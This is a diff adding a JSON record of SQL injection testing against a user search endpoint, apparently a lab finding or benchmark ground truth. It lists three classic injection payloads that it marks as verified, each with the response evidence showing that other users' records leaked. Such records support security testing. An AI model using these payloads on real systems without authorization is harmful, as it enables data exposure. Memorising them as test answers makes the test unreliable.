@@ -1,0 +1,38 @@
+{
+    "endpoint": "/users/search",
+    "method": "POST",
+    "parameter": "term",
+    "baseline": {
+        "alice_search": "Alice appears; admin and bob absent",
+        "no_match_search": "No matching users found"
+    },
+    "verified_payloads": [
+        {
+            "payload": "' OR '1'='1",
+            "http_status": 200,
+            "admin_occurrences": 1,
+            "alice_occurrences": 2,
+            "bob_occurrences": 1,
+            "ground_truth": "Evidence consistent with successful SQL injection"
+        },
+        {
+            "payload": "' AND '1'='1' --",
+            "http_status": 200,
+            "admin_occurrences": 1,
+            "alice_occurrences": 2,
+            "bob_occurrences": 1,
+            "ground_truth": "Evidence consistent with successful SQL injection"
+        },
+        {
+            "payload": "' OR 1=1--",
+            "http_status": 200,
+            "admin_occurrences": 1,
+            "alice_occurrences": 2,
+            "bob_occurrences": 1,
+            "ground_truth": "Evidence consistent with successful SQL injection"
+        }
+    ],
+    "limitations": [
+        "Occurrence counts are based on HTML response bodies; they are not direct database query logs."
+    ]
+}
